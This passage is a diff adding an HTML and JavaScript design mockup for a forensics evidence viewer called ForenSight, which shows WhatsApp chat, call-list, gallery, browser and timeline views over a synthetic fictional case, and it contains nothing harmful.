@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>ForenSight — alternate views mockup</title>
+<style>
+@font-face{font-family:"IBM Plex Sans";src:url(../../src/report-template/src/fonts/plex-sans-400.woff2) format("woff2");font-weight:400}
+@font-face{font-family:"IBM Plex Sans";src:url(../../src/report-template/src/fonts/plex-sans-500.woff2) format("woff2");font-weight:500}
+@font-face{font-family:"IBM Plex Sans";src:url(../../src/report-template/src/fonts/plex-sans-600.woff2) format("woff2");font-weight:600}
+@font-face{font-family:"IBM Plex Mono";src:url(../../src/report-template/src/fonts/plex-mono-400.woff2) format("woff2");font-weight:400}
+:root{--bg:#0f172a;--surf:#1e293b;--ter:#334155;--cyan:#06b6d4;--blue:#3b82f6;--blue-l:#60a5fa;--violet:#a78bfa;--em:#10b981;--amber:#f59e0b;--rose:#f43f5e;--red:#ef4444;--slate:#64748b;--t1:#f8fafc;--t2:#cbd5e1;--t3:#64748b;--line:rgba(148,163,184,.14);--glass:rgba(30,41,59,.55)}
+*{box-sizing:border-box}
+body{margin:0;font:15px/1.5 "IBM Plex Sans",system-ui,sans-serif;color:var(--t1);background:linear-gradient(135deg,#0f172a,#1e293b,#0f172a) fixed}
+.mono{font-family:"IBM Plex Mono",ui-monospace,monospace}
+header.top{position:sticky;top:0;z-index:20;padding:18px 32px;background:rgba(15,23,42,.72);backdrop-filter:blur(20px) saturate(160%);border-bottom:1px solid var(--line);display:flex;align-items:baseline;gap:18px}
+header.top h1{margin:0;font-size:24px;letter-spacing:-.01em;font-weight:600}
+header.top span{color:var(--t2);font-size:13px}
+main{max-width:1320px;margin:0 auto;padding:28px 32px 80px}
+h2{font-size:30px;letter-spacing:-.02em;line-height:1.1;margin:40px 0 6px;font-weight:600}
+h2+p.lede{color:var(--t2);margin:0 0 18px;max-width:900px}
+.card{background:var(--glass);border:1px solid var(--line);border-radius:14px;backdrop-filter:blur(14px)}
+.sub-head{display:flex;align-items:flex-end;justify-content:space-between;padding:18px 20px 14px;border-bottom:1px solid var(--line)}
+.sub-head .t{font-size:30px;font-weight:600;letter-spacing:-.02em;line-height:1.05}
+.sub-head .p{font-size:12px;color:var(--t3);margin-top:4px}
+.seg{display:inline-flex;background:var(--bg);border:1px solid var(--line);border-radius:10px;padding:3px;gap:2px}
+.seg button{all:unset;cursor:pointer;padding:6px 14px;border-radius:7px;font-size:13px;font-weight:500;color:var(--t2);transition:background .15s,color .15s}
+.seg button:active{transform:scale(.97)}
+.seg button[aria-pressed=true]{background:var(--ter);color:var(--t1);box-shadow:inset 0 0 0 1px rgba(6,182,212,.45)}
+.seg button:focus-visible{outline:2px solid var(--cyan)}
+/* ---- table view ---- */
+table{width:100%;border-collapse:collapse;font-size:13px}
+th{text-align:left;color:var(--t3);font-weight:500;padding:9px 12px;border-bottom:1px solid var(--line);position:sticky;top:0;background:var(--surf)}
+td{padding:8px 12px;border-bottom:1px solid rgba(148,163,184,.07);color:var(--t2);white-space:nowrap;max-width:360px;overflow:hidden;text-overflow:ellipsis}
+.tbl-wrap{height:620px;overflow:auto}
+/* ---- chat view ---- */
+.chat{display:grid;grid-template-columns:330px 1fr 0px;height:620px;transition:grid-template-columns .3s cubic-bezier(.2,.8,.2,1)}
+.chat.drawer-open{grid-template-columns:330px 1fr 320px}
+.clist{border-right:1px solid var(--line);display:flex;flex-direction:column;min-height:0}
+.clist .search{padding:12px}
+input.q{width:100%;background:var(--bg);border:1px solid var(--line);border-radius:9px;padding:8px 11px;color:var(--t1);font:inherit;font-size:13px}
+input.q:focus{outline:none;border-color:var(--cyan)}
+.chips{display:flex;gap:6px;padding:0 12px 10px;flex-wrap:wrap}
+.chip{font-size:11px;padding:3px 9px;border-radius:99px;background:var(--ter);color:var(--t2);cursor:pointer;border:1px solid transparent}
+.chip.on{border-color:var(--cyan);color:var(--t1)}
+.threads{overflow:auto;flex:1}
+.th{display:flex;gap:11px;padding:10px 12px;cursor:pointer;border-left:3px solid transparent}
+.th:hover{background:rgba(51,65,85,.35)}
+.th.on{background:rgba(6,182,212,.08);border-left-color:var(--cyan)}
+.av{width:40px;height:40px;border-radius:50%;flex:none;display:grid;place-items:center;font-weight:600;font-size:14px;color:#0f172a}
+.th .mid{flex:1;min-width:0}
+.th .n{display:flex;justify-content:space-between;gap:8px;font-weight:500;font-size:14px}
+.th .n time{font-size:11px;color:var(--t3);font-weight:400}
+.th .last{font-size:12.5px;color:var(--t3);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.th .meta{display:flex;gap:6px;margin-top:3px}
+.tag{font-size:10.5px;padding:1px 7px;border-radius:99px;background:var(--ter);color:var(--t2)}
+.tag.del{background:rgba(244,63,94,.15);color:#fda4af}
+.tag.hit{background:rgba(245,158,11,.15);color:#fcd34d}
+.conv{display:flex;flex-direction:column;min-width:0;min-height:0}
+.chead{display:flex;align-items:center;gap:12px;padding:10px 16px;border-bottom:1px solid var(--line);background:rgba(15,23,42,.45)}
+.chead .who{flex:1}
+.chead .who b{font-weight:600}
+.chead .who div{font-size:12px;color:var(--t3)}
+.chead input.q{width:200px}
+.stream{flex:1;overflow:auto;padding:14px 22px 22px;background:
+ radial-gradient(circle at 1px 1px,rgba(148,163,184,.07) 1px,transparent 0) 0 0/22px 22px}
+.day{position:sticky;top:0;z-index:2;text-align:center;margin:14px 0 10px}
+.day span{font-size:11.5px;padding:4px 12px;border-radius:99px;background:rgba(30,41,59,.85);backdrop-filter:blur(10px);color:var(--t2);border:1px solid var(--line)}
+.row{display:flex;margin:3px 0}
+.row.out{justify-content:flex-end}
+.b{max-width:62%;padding:7px 11px 5px;border-radius:14px;position:relative;cursor:pointer;font-size:14px;line-height:1.42;border:1px solid transparent;transition:border-color .12s}
+.b:hover{border-color:rgba(6,182,212,.5)}
+.b.sel{border-color:var(--cyan);box-shadow:0 0 0 3px rgba(6,182,212,.18)}
+.in .b{background:var(--surf);border-top-left-radius:4px}
+.out .b{background:rgba(6,182,212,.17);border-top-right-radius:4px}
+.b .s{font-size:12px;font-weight:600;margin-bottom:1px}
+.b .ft{display:flex;gap:6px;justify-content:flex-end;align-items:center;font-size:10.5px;color:var(--t3);margin-top:2px}
+.b.deleted{background:transparent;border:1px dashed rgba(244,63,94,.55);color:#fda4af;font-style:italic}
+.b mark{background:rgba(245,158,11,.35);color:inherit;border-radius:3px;padding:0 1px}
+.b .att{display:flex;gap:10px;align-items:center;background:rgba(15,23,42,.45);border-radius:9px;padding:8px 10px;margin:2px 0 4px}
+.b .att .ic{width:34px;height:34px;border-radius:8px;display:grid;place-items:center;background:var(--ter);font-size:11px;font-weight:600;color:var(--t2)}
+.b .att small{display:block;color:var(--t3);font-size:11px}
+.b .loc{width:240px;height:110px;border-radius:9px;margin:2px 0 4px;background:
+ linear-gradient(rgba(6,182,212,.1),rgba(6,182,212,.03)),repeating-linear-gradient(0deg,transparent 0 19px,rgba(148,163,184,.12) 19px 20px),repeating-linear-gradient(90deg,transparent 0 19px,rgba(148,163,184,.12) 19px 20px);position:relative}
+.b .loc:after{content:"";position:absolute;left:50%;top:45%;width:14px;height:14px;border-radius:50%;background:var(--rose);box-shadow:0 0 0 5px rgba(244,63,94,.25);transform:translate(-50%,-50%)}
+.b .hitflag{position:absolute;top:-8px;right:-6px;font-size:10px;padding:1px 6px;border-radius:99px;background:var(--amber);color:#0f172a;font-weight:600}
+.sys{text-align:center;margin:8px 0}
+.sys span{font-size:12px;padding:4px 12px;border-radius:9px;background:rgba(51,65,85,.55);color:var(--t2)}
+.call{display:flex;align-items:center;gap:10px}
+.call .ci{width:30px;height:30px;border-radius:50%;display:grid;place-items:center;background:rgba(16,185,129,.18);color:#6ee7b7;font-size:14px}
+.call.missed .ci{background:rgba(244,63,94,.18);color:#fda4af}
+.drawer{border-left:1px solid var(--line);overflow:auto;background:rgba(15,23,42,.6);font-size:12.5px}
+.drawer .in-d{padding:16px;min-width:320px}
+.drawer h4{margin:0 0 10px;font-size:14px}
+.kv{display:grid;grid-template-columns:120px 1fr;gap:4px 10px}
+.kv dt{color:var(--t3)}
+.kv dd{margin:0;color:var(--t2);word-break:break-word}
+.xbtn{all:unset;cursor:pointer;float:right;color:var(--t3);font-size:18px;line-height:1}
+.legend{display:flex;gap:16px;flex-wrap:wrap;font-size:12px;color:var(--t3);padding:10px 20px;border-top:1px solid var(--line)}
+/* ---- gallery ---- */
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(400px,1fr));gap:18px}
+.v{padding:16px;display:flex;flex-direction:column;gap:10px}
+.v h3{margin:0;font-size:17px;font-weight:600;letter-spacing:-.005em}
+.v .for{font-size:12px;color:var(--t3)}
+.v .for b{color:var(--t2);font-weight:500}
+.v .why{font-size:13px;color:var(--t2)}
+.demo{background:rgba(15,23,42,.55);border:1px solid var(--line);border-radius:10px;padding:12px;min-height:170px;font-size:12px;overflow:hidden}
+.pill{display:inline-block;font-size:10.5px;padding:1px 7px;border-radius:99px;background:var(--ter);color:var(--t2)}
+.lane{display:grid;grid-template-columns:90px 1fr;align-items:center;gap:8px;margin:5px 0}
+.lane .bar{position:relative;height:16px;background:rgba(51,65,85,.35);border-radius:4px}
+.lane .bar i{position:absolute;top:2px;height:12px;border-radius:3px}
+.term{font-family:"IBM Plex Mono",monospace;font-size:11.5px;color:#a7f3d0;line-height:1.6}
+.term .p{color:var(--cyan)} .term .c{color:var(--t3)} .term .w{color:#fda4af}
+.tree div{padding:2px 0;white-space:nowrap}
+.tree .d{color:#fda4af;text-decoration:line-through}
+.ph{display:grid;grid-template-columns:repeat(5,1fr);gap:5px}
+.ph div{aspect-ratio:1;border-radius:6px;position:relative}
+.ph div.x:after{content:"deleted";position:absolute;bottom:3px;left:3px;font-size:9px;background:var(--rose);color:#fff;padding:0 4px;border-radius:4px}
+.ph div.g:before{content:"●";position:absolute;top:2px;right:4px;font-size:10px;color:#fff}
+.cal{display:grid;grid-template-columns:repeat(7,1fr);gap:3px}
+.cal div{aspect-ratio:1.4;border-radius:3px}
+.apps{display:grid;grid-template-columns:repeat(6,1fr);gap:9px;text-align:center;font-size:10px;color:var(--t2)}
+.apps i{display:block;width:38px;height:38px;margin:0 auto 3px;border-radius:10px}
+.contact{display:flex;gap:10px;align-items:center;padding:6px 0;border-bottom:1px solid var(--line)}
+.recents div{display:flex;justify-content:space-between;padding:5px 0;border-bottom:1px solid var(--line)}
+.recents .m{color:#fda4af}
+.cards3{display:grid;grid-template-columns:1fr 1fr;gap:8px}
+.cards3>div{background:var(--surf);border-radius:8px;padding:8px}
+.net{position:relative;height:160px}
+.net b{position:absolute;padding:3px 8px;border-radius:7px;background:var(--surf);border:1px solid var(--line);font-weight:500;font-size:11px}
+.note{font-size:12.5px;color:var(--t3);margin-top:12px}
+.matrix td,.matrix th{white-space:normal}
+.matrix td:first-child{color:var(--t1);font-weight:500;width:220px}
+@media (prefers-reduced-motion:reduce){.chat{transition:none}}
+</style>
+</head>
+<body>
+<header class="top"><h1>ForenSight</h1><span>Alternate views — design mockup · synthetic data only · nothing here is case data</span></header>
+<main>
+
+<h2>1 · WhatsApp — Table ⇄ Chat toggle</h2>
+<p class="lede">Every sub-artifact keeps its table (the default, the evidentiary record). A segmented toggle in the sub-artifact header adds a second view. Same rows, same filters, same detail drawer. Try it: pick a chat, search inside it, click any bubble to see the underlying record.</p>
+
+<div class="card">
+  <div class="sub-head">
+    <div><div class="t">WhatsApp Messages</div><div class="p">WhatsApp · iPhone</div></div>
+    <div class="seg" role="group" aria-label="View">
+      <button id="bt-table" aria-pressed="false">Table</button>
+      <button id="bt-chat" aria-pressed="true">Chat</button>
+    </div>
+  </div>
+  <div id="v-table" class="tbl-wrap" hidden></div>
+  <div id="v-chat" class="chat">
+    <div class="clist">
+      <div class="search"><input class="q" id="tq" placeholder="Search chats, numbers, names…"></div>
+      <div class="chips"><span class="chip on" data-f="all">All</span><span class="chip" data-f="ind">1:1</span><span class="chip" data-f="grp">Groups</span><span class="chip" data-f="del">Has deleted</span><span class="chip" data-f="hit">Has hits</span></div>
+      <div class="threads" id="threads"></div>
+    </div>
+    <div class="conv">
+      <div class="chead"><div class="av" id="hav"></div><div class="who"><b id="hname"></b><div id="hsub"></div></div><input class="q" id="mq" placeholder="Find in chat…"></div>
+      <div class="stream" id="stream"></div>
+    </div>
+    <div class="drawer"><div class="in-d" id="drawer"></div></div>
+  </div>
+  <div class="legend"><span>▸ right = sent by device owner · left = received</span><span style="color:#fda4af">▸ dashed red = deleted message (recovered stub)</span><span style="color:#fcd34d">▸ amber badge = analyzer hit (PII / keyword)</span><span>▸ centre pills = group events &amp; calls, merged in time order</span></div>
+</div>
+<p class="note">Scale: the real iPhone run has ~343 k WhatsApp messages. The chat list is built once from the facts; the conversation pane renders only the visible window (virtualised, same as the table), so a 40 k-message chat opens instantly. Group events and WhatsApp Calls for that chat are interleaved by timestamp; SMS/iMessage “Messages” gets the identical view.</p>
+
+<h2>2 · A second view for every module</h2>
+<p class="lede">Not 208 bespoke screens — 17 view types, each matched to how an investigator already thinks about that kind of evidence. Each sub-artifact gets the one that fits (table always stays). Laptop and phone share the same types.</p>
+
+<div class="grid" id="gallery"></div>
+
+<h2>3 · Which sub-artifact gets which view</h2>
+<p class="lede">Complete mapping. Sub-artifacts not listed (disclosures, integrity, coverage records) stay table-only — a second view would add nothing.</p>
+<div class="card" style="overflow:auto"><table class="matrix" id="matrix"><thead><tr><th>View</th><th>Laptop (Windows / macOS / Linux)</th><th>Phone (iOS / Android)</th></tr></thead><tbody></tbody></table></div>
+</main>
+
+<script>
+// ---------- synthetic data ----------
+const COL=['#06b6d4','#a78bfa','#f59e0b','#10b981','#60a5fa','#f472b6','#93c5fd'];
+const ME='Device owner';
+const chats=[
+ {id:1,name:'Rahul K',num:'+91 98xxx 10234',type:'ind'},
+ {id:2,name:'Shipment 🚚',num:'Group · 14 members',type:'grp'},
+ {id:3,name:'+44 7700 900123',num:'Not in contacts',type:'ind'},
+ {id:4,name:'Ananya',num:'+91 99xxx 55821',type:'ind'},
+ {id:5,name:'Family',num:'Group · 6 members',type:'grp'}];
+const D=(d,h,m)=>new Date(Date.UTC(2026,9,d,h,m));
+let rid=9000;const M=[];
+const add=(c,t,dir,body,o={})=>M.push({record_id:'wa-'+(rid++),chat:c,ts:t,direction:dir,body,sender:o.sender||(dir==='out'?ME:chats[c-1].name),kind:o.kind||'text',...o});
+add(1,D(12,9,2),'in','Bhai kal ka plan pakka?');
+add(1,D(12,9,4),'out','Haan. Same place, 11 baje');
+add(1,D(12,9,5),'in','Paise ready rakhna — 2.5 lakh');
+add(1,D(12,9,7),'out','',{kind:'deleted'});
+add(1,D(12,9,8),'in','?? kya bheja tha');
+add(1,D(12,21,40),'out','Account number bhej: 50100234567812',{hit:'PII · Bank account'});
+add(1,D(12,21,41),'in','',{kind:'file',file:'invoice_oct.pdf',size:'214 KB'});
+add(1,D(13,10,58),'in','',{kind:'location',lat:'28.6129',lon:'77.2295'});
+add(1,D(13,11,2),'out','Pahunch gaya');
+add(1,D(13,11,30),'in','',{kind:'call',call:'Voice call · 4 min 12 s',answered:true});
+add(1,D(14,1,15),'out','Phone switch off kar raha hu. Delete chats',{hit:'Keyword · anti-forensics'});
+add(2,D(11,8,0),'sys','Rahul K created group “Shipment 🚚”',{kind:'event'});
+add(2,D(11,8,1),'sys','Rahul K added you',{kind:'event'});
+add(2,D(11,8,5),'in','Consignment Friday ko niklega',{sender:'Rahul K'});
+add(2,D(11,8,9),'in','Driver ka number: 98xxx 44120',{sender:'Vikram',hit:'PII · Phone'});
+add(2,D(11,8,12),'out','Ok');
+add(2,D(12,19,0),'in','',{kind:'file',file:'route.jpg',size:'1.8 MB',sender:'Vikram'});
+add(2,D(12,19,4),'in','',{kind:'deleted',sender:'Rahul K'});
+add(2,D(13,7,30),'sys','Vikram left',{kind:'event'});
+add(2,D(13,7,31),'sys','Rahul K removed +91 97xxx 12090',{kind:'event'});
+add(2,D(13,9,0),'in','Sab theek hai. Koi msg mat karna',{sender:'Rahul K'});
+add(3,D(10,23,50),'in','Your parcel is held. Pay customs fee at bit.ly/xxxx',{hit:'Keyword · URL'});
+add(3,D(10,23,59),'in','',{kind:'call',call:'Missed voice call',answered:false});
+add(4,D(9,18,0),'in','Movie tonight?');add(4,D(9,18,3),'out','Can’t, busy this week');add(4,D(9,18,4),'in','😕 ok');
+add(5,D(8,7,0),'in','Good morning ☀️',{sender:'Mom'});add(5,D(8,7,20),'out','Morning!');add(5,D(8,7,22),'in','',{kind:'file',file:'IMG_2231.HEIC',size:'2.4 MB',sender:'Papa'});
+const byChat=id=>M.filter(m=>m.chat===id).sort((a,b)=>a.ts-b.ts);
+const initials=n=>n.startsWith('+')?n.slice(0,3):n.replace(/[^A-Za-z0-9 +]/g,'').trim().split(/\s+/).map(w=>w[0]).slice(0,2).join('')||'#';
+const fmtT=d=>d.toISOString().slice(11,16);
+const fmtD=d=>d.toLocaleDateString('en-GB',{weekday:'short',day:'numeric',month:'short',year:'numeric',timeZone:'UTC'});
+const esc=s=>String(s).replace(/[&<>"]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]));
+const preview=m=>m.kind==='deleted'?'🚫 This message was deleted':m.kind==='file'?'📎 '+m.file:m.kind==='location'?'📍 Location':m.kind==='call'?'📞 '+m.call:m.body;
+const senderCol=n=>COL[[...n].reduce((a,c)=>a+c.charCodeAt(0),0)%COL.length];
+
+// ---------- chat list ----------
+let cur=1,filt='all',sel=null;
+function renderThreads(){
+ const q=document.getElementById('tq').value.toLowerCase();
+ document.getElementById('threads').innerHTML=chats.filter(c=>{
+  const ms=byChat(c.id);
+  if(filt==='ind'&&c.type!=='ind')return false;if(filt==='grp'&&c.type!=='grp')return false;
+  if(filt==='del'&&!ms.some(m=>m.kind==='deleted'))return false;if(filt==='hit'&&!ms.some(m=>m.hit))return false;
+  return !q||(c.name+c.num).toLowerCase().includes(q)||ms.some(m=>(m.body||'').toLowerCase().includes(q));
+ }).map(c=>{const ms=byChat(c.id),l=ms[ms.length-1],nd=ms.filter(m=>m.kind==='deleted').length,nh=ms.filter(m=>m.hit).length;
+  return `<div class="th ${c.id===cur?'on':''}" data-id="${c.id}"><div class="av" style="background:${senderCol(c.name)}">${esc(initials(c.name))}</div><div class="mid"><div class="n"><span>${esc(c.name)}</span><time>${fmtD(l.ts).slice(5,11)}</time></div><div class="last">${esc(preview(l))}</div><div class="meta"><span class="tag">${ms.length} msgs</span>${nd?`<span class="tag del">${nd} deleted</span>`:''}${nh?`<span class="tag hit">${nh} hits</span>`:''}</div></div></div>`}).join('');
+}
+// ---------- conversation ----------
+function renderConv(){
+ const c=chats[cur-1],q=document.getElementById('mq').value.trim().toLowerCase();
+ document.getElementById('hav').textContent=initials(c.name);document.getElementById('hav').style.background=senderCol(c.name);
+ const ms=byChat(cur);
+ document.getElementById('hname').textContent=c.name;
+ document.getElementById('hsub').textContent=`${c.num} · ${ms.length} records · ${fmtD(ms[0].ts)} → ${fmtD(ms[ms.length-1].ts)}`;
+ let html='',lastDay='';
+ for(const m of ms){
+  const day=fmtD(m.ts);if(day!==lastDay){html+=`<div class="day"><span>${day}</span></div>`;lastDay=day}
+  if(m.kind==='event'){html+=`<div class="sys"><span>👥 ${esc(m.body)} · ${fmtT(m.ts)}</span></div>`;continue}
+  const out=m.direction==='out';let inner='';
+  const grpSender=c.type==='grp'&&!out?`<div class="s" style="color:${senderCol(m.sender)}">${esc(m.sender)}</div>`:'';
+  let body=esc(m.body||'');if(q&&body.toLowerCase().includes(q))body=body.replace(new RegExp(q.replace(/[.*+?^${}()|[\]\\]/g,'\\$&'),'gi'),x=>`<mark>${x}</mark>`);
+  if(m.kind==='deleted')inner=`🚫 This message was deleted`;
+  else if(m.kind==='file')inner=`<div class="att"><div class="ic">${esc(m.file.split('.').pop().toUpperCase())}</div><div>${esc(m.file)}<small>${m.size} · attachment</small></div></div>`;
+  else if(m.kind==='location')inner=`<div class="loc"></div><div class="mono" style="font-size:11.5px">${m.lat}, ${m.lon}</div>`;
+  else if(m.kind==='call')inner=`<div class="call ${m.answered?'':'missed'}"><div class="ci">📞</div><div>${esc(m.call)}</div></div>`;
+  else inner=body;
+  const dim=q&&!(m.body||'').toLowerCase().includes(q)?' style="opacity:.35"':'';
+  html+=`<div class="row ${out?'out':'in'}"${dim}><div class="b ${m.kind==='deleted'?'deleted':''} ${sel===m.record_id?'sel':''}" data-r="${m.record_id}">${m.hit?`<span class="hitflag">${esc(m.hit.split(' · ')[0])}</span>`:''}${grpSender}${inner}<div class="ft">${fmtT(m.ts)} UTC${out?' · sent':''}</div></div></div>`;
+ }
+ const s=document.getElementById('stream');s.innerHTML=html;s.scrollTop=s.scrollHeight;
+}
+function openDrawer(r){
+ const m=M.find(x=>x.record_id===r);sel=r;
+ const c=chats[m.chat-1];
+ const f={'Record ID':m.record_id,'Chat':c.name,'Chat type':c.type==='grp'?'Group':'Individual','Direction':m.direction==='out'?'Sent':'Received','Sender':m.sender,'Time (UTC)':m.ts.toISOString().replace('T',' ').slice(0,19),'Message type':m.kind,'Body':m.body||'—','Deleted':m.kind==='deleted'?'Yes':'No','Attachment':m.file?m.file+' ('+m.size+')':'—','GPS':m.lat?m.lat+', '+m.lon:'—','Analyzer hit':m.hit||'—','Source':'ChatStorage.sqlite · ZWAMESSAGE'};
+ document.getElementById('drawer').innerHTML=`<button class="xbtn" id="xd" aria-label="Close">×</button><h4>Record detail</h4><dl class="kv">${Object.entries(f).map(([k,v])=>`<dt>${k}</dt><dd>${esc(v)}</dd>`).join('')}</dl><p class="note">Same drawer the table row opens — the chat view is a lens, the record is unchanged.</p>`;
+ document.getElementById('v-chat').classList.add('drawer-open');renderConv();
+ const s=document.getElementById('stream'),b=s.querySelector(`[data-r="${r}"]`);if(b)b.scrollIntoView({block:'center'});
+}
+document.getElementById('threads').addEventListener('pointerdown',e=>{const t=e.target.closest('.th');if(!t)return;cur=+t.dataset.id;sel=null;document.getElementById('v-chat').classList.remove('drawer-open');renderThreads();renderConv()});
+document.getElementById('stream').addEventListener('click',e=>{const b=e.target.closest('.b');if(b)openDrawer(b.dataset.r)});
+document.getElementById('drawer').addEventListener('click',e=>{if(e.target.id==='xd'){sel=null;document.getElementById('v-chat').classList.remove('drawer-open');renderConv()}});
+document.getElementById('tq').addEventListener('input',renderThreads);
+document.getElementById('mq').addEventListener('input',renderConv);
+document.querySelectorAll('.chip').forEach(ch=>ch.addEventListener('click',()=>{document.querySelectorAll('.chip').forEach(x=>x.classList.remove('on'));ch.classList.add('on');filt=ch.dataset.f;renderThreads()}));
+// ---------- table ----------
+function renderTable(){
+ const rows=[...M].sort((a,b)=>a.ts-b.ts);
+ document.getElementById('v-table').innerHTML=`<table><thead><tr><th>Time (UTC)</th><th>Chat</th><th>Direction</th><th>Sender</th><th>Message</th><th>Type</th><th>Deleted</th><th>Record ID</th></tr></thead><tbody>${rows.map(m=>`<tr><td class="mono">${m.ts.toISOString().replace('T',' ').slice(0,16)}</td><td>${esc(chats[m.chat-1].name)}</td><td>${m.direction==='out'?'Sent':m.direction==='in'?'Received':'—'}</td><td>${esc(m.sender)}</td><td>${esc(preview(m))}</td><td>${m.kind}</td><td>${m.kind==='deleted'?'Yes':''}</td><td class="mono">${m.record_id}</td></tr>`).join('')}</tbody></table>`;
+}
+function setView(v){document.getElementById('bt-table').setAttribute('aria-pressed',v==='table');document.getElementById('bt-chat').setAttribute('aria-pressed',v==='chat');document.getElementById('v-table').hidden=v!=='table';document.getElementById('v-chat').hidden=v!=='chat';document.getElementById('v-chat').style.display=v==='chat'?'':'none'}
+document.getElementById('bt-table').addEventListener('pointerdown',()=>setView('table'));
+document.getElementById('bt-chat').addEventListener('pointerdown',()=>setView('chat'));
+renderThreads();renderConv();renderTable();
+
+// ---------- gallery ----------
+const bars=(rows)=>rows.map(([l,segs])=>`<div class="lane"><span>${l}</span><div class="bar">${segs.map(([x,w,c])=>`<i style="left:${x}%;width:${w}%;background:${c}"></i>`).join('')}</div></div>`).join('');
+const V=[
+ {n:'Chat',why:'Read a conversation the way the suspect saw it — who said what, in order, with deletions and attachments in place.',lap:'Messaging app stores (when collected)',ph:'WhatsApp Messages · Messages (SMS/iMessage) · WhatsApp Group Events (inline) · WhatsApp Calls (inline)',demo:'<div style="display:flex;flex-direction:column;gap:5px"><div style="align-self:flex-start;background:#1e293b;padding:5px 9px;border-radius:10px">Paise ready rakhna</div><div style="align-self:flex-end;background:rgba(6,182,212,.17);padding:5px 9px;border-radius:10px">Haan, 11 baje</div><div style="align-self:flex-end;border:1px dashed #f43f5e;color:#fda4af;padding:5px 9px;border-radius:10px;font-style:italic">🚫 deleted</div><div style="align-self:center" class="pill">👥 Vikram left</div></div>'},
+ {n:'Recents (call list)',why:'Phone-style call history: missed calls in red, duration, direction, and the same number’s calls grouped.',lap:'—',ph:'Call Log · WhatsApp Calls',demo:'<div class="recents"><div><span>Rahul K <span class="pill">WhatsApp</span></span><span>↗ 4m 12s</span></div><div class="m"><span>+44 7700 900123</span><span>missed · 23:59</span></div><div><span>Ananya (3)</span><span>↙ 1m 02s</span></div><div class="m"><span>Unknown</span><span>missed · 02:14</span></div></div>'},
+ {n:'Person card',why:'One card per human: every number/email/account, how often you talked, first and last contact, and links into each chat and call.',lap:'User Accounts · Recently Logged-On Users · Accounts (passwd/group) · Saved Logins',ph:'Contacts · Contact Interactions · Accounts',demo:'<div class="contact"><div class="av" style="background:#06b6d4;width:34px;height:34px">RK</div><div><b>Rahul K</b><div style="color:#64748b">+91 98xxx 10234 · 3 412 msgs · 61 calls</div><div style="color:#64748b">first 02 Mar · last 14 Oct 01:15</div></div></div><div class="contact"><div class="av" style="background:#a78bfa;width:34px;height:34px">+44</div><div><b>+44 7700 900123</b><div style="color:#fda4af">not in contacts · 2 msgs · 1 missed call</div></div></div>'},
+ {n:'Gallery',why:'Thumbnails first. Deleted, hidden and GPS-tagged items badged; click opens the record and the image.',lap:'Recovered Pictures · Recovered Media · QuickLook Thumbnail Cache · Desktop Screenshot',ph:'Photos · Media',demo:'<div class="ph">'+[0,1,2,3,4,5,6,7,8,9].map(i=>`<div class="${i%4===1?'x':''} ${i%3===0?'g':''}" style="background:linear-gradient(135deg,${COL[i%7]}55,${COL[(i+2)%7]}22)"></div>`).join('')+'</div><div style="margin-top:6px;color:#64748b">● = has GPS · red = deleted · hidden album shown separately</div>'},
+ {n:'Group roster',why:'Who created the group, who is in it now, who left or was removed and when — a member timeline instead of counts.',lap:'—',ph:'WhatsApp Group Summary',demo:'<div><b>Shipment 🚚</b> <span class="pill">created by Rahul K · 11 Oct</span></div>'+bars([['Rahul K',[[0,100,'#06b6d4']]],['You',[[2,98,'#a78bfa']]],['Vikram',[[2,60,'#f59e0b']]],['+91 97…',[[2,61,'#f43f5e']]]])+'<div style="color:#64748b">bar = membership period · red end = removed</div>'},
+ {n:'Reader',why:'Notebook-style list on the left, the full note/document on the right, with hits highlighted in the text.',lap:'Document Content · Recovered Documents · Archive Contents',ph:'Notes',demo:'<div style="display:grid;grid-template-columns:110px 1fr;gap:10px"><div style="color:#64748b;line-height:1.9">📒 Accounts<br><b style="color:#f8fafc">📒 Oct plan</b><br>🔒 Locked note<br><span style="color:#fda4af">🗑 deleted note</span></div><div style="color:#cbd5e1">Collect from Vikram Fri.<br>Send <mark style="background:rgba(245,158,11,.35);color:inherit">50100234567812</mark> balance…</div></div>'},
+ {n:'Browser',why:'History grouped into sessions per day like a browser’s own History page — searches, visits and the download they led to, in one flow.',lap:'Browsing History · Search Terms · Downloads · Bookmarks · Top Sites · Open Tabs · Executable Download · Download Provenance',ph:'Browsing History',demo:'<div style="color:#64748b">Tue 13 Oct · session 22:10–22:41 · Brave</div><div>🔎 “how to wipe iphone permanently”</div><div style="padding-left:14px">↳ support.example.com/erase</div><div style="padding-left:14px">↳ forum.example.net/thread/88</div><div>⬇ <span style="color:#fcd34d">cleaner_setup.exe</span> <span class="pill">executable</span></div>'},
+ {n:'Day timeline',why:'Swimlanes per source across a day: when the person logged in, ran programs, typed commands, and when the machine was idle.',lap:'Process Execution · Prefetch · UserAssist · BAM/DAM · Amcache · Logon Events · Interactive Sessions · RDP Sessions · journald · Unified Logs · App Usage · Unusual-Hours Activity',ph:'Process Activity · iPhone Unified Log Events · Android Log Events · Logged Process Starts · App Usage · Activity Day',demo:'<div style="display:flex;justify-content:space-between;color:#64748b;padding-left:98px"><span>00</span><span>06</span><span>12</span><span>18</span><span>24</span></div>'+bars([['Logons',[[5,2,'#10b981'],[70,3,'#10b981']]],['Programs',[[6,20,'#06b6d4'],[72,8,'#06b6d4'],[94,4,'#f43f5e']]],['Shell',[[93,3,'#f59e0b']]],['USB',[[95,1,'#a78bfa']]]])+'<div style="color:#64748b">red = 01:15 activity flagged unusual-hours</div>'},
+ {n:'File explorer',why:'Folder tree like Finder/Explorer, with deleted files shown in place (struck through) and every timestamp source merged per file.',lap:'NTFS $MFT (Deleted) · Recycle Bin · Trash · ShellBags · LNK Files · JumpLists · Recent Items · Recent Files (XBEL) · File Activity Timeline · $UsnJrnl · FSEvents · ext4/XFS/Btrfs (Deleted) · file categories',ph:'—',demo:'<div class="tree mono"><div>📁 Users/priya</div><div>&nbsp;&nbsp;📁 Documents</div><div>&nbsp;&nbsp;&nbsp;&nbsp;📄 ledger.xlsx <span class="pill">opened 4×</span></div><div class="d">&nbsp;&nbsp;&nbsp;&nbsp;📄 accounts_oct.pdf</div><div>&nbsp;&nbsp;📁 Downloads</div><div>&nbsp;&nbsp;&nbsp;&nbsp;📦 cleaner_setup.exe <span class="pill">ran</span></div></div>'},
